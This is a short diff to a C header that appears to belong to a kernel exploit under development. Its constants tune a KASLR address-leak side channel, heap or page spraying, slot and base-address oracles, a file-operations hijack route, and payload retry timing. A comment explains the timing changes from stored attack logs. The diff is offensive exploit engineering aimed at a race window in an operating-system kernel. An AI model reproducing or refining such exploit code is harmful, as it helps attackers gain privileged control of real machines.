@@ -50,12 +50,16 @@
 #define SLIDE_KSNITCH_APPENDED_FUTEXES 2048
 #define SLIDE_KSNITCH_REPEAT_MEASUREMENT 64
 #define SLIDE_KSNITCH_AVERAGE 8
-/* Rebuild the sprayed page for each physical trigger. */
-#define SLIDE_PHYSICAL_SLOT_DELAYS_USEC \
-  25000, 25000, 20000, 25000, 20000
-#define SLIDE_VIRTUAL_BASE_DELAY_USEC 25000
-#define APP_PAYLOAD_ATTEMPT_DELAYS_USEC 25000, 25000, 20000, 25000
+/* v8: one fresh attempt per delay.  In every stored log a slot window hit
+ * only ever happened on the first in-process try (write attempt=1/5),
+ * never on the retries, so each slot is tried once per attempt and the
+ * delay sweep happens across attempts instead.  The attempt-level delay
+ * (APP_PAYLOAD_ATTEMPT_DELAYS_USEC -> PSELECT_DELAY_USEC) now drives every
+ * stage of that attempt (physical slots, virtual-base oracle, fops). */
+#define APP_PAYLOAD_ATTEMPT_DELAYS_USEC \
+  15000, 20000, 25000, 30000, 35000
 #define APP_FOPS_ROUTE_USE_PSELECT_DELAY 1
+#define APP_FOPS_STAGE_ATTEMPTS 3
 #define SLIDE_BANK_SLOTS 4
 #define SLIDE_BANK_TASK_OFF 0x1000
 #define SLIDE_BANK_TASK_STRIDE 0x1c0
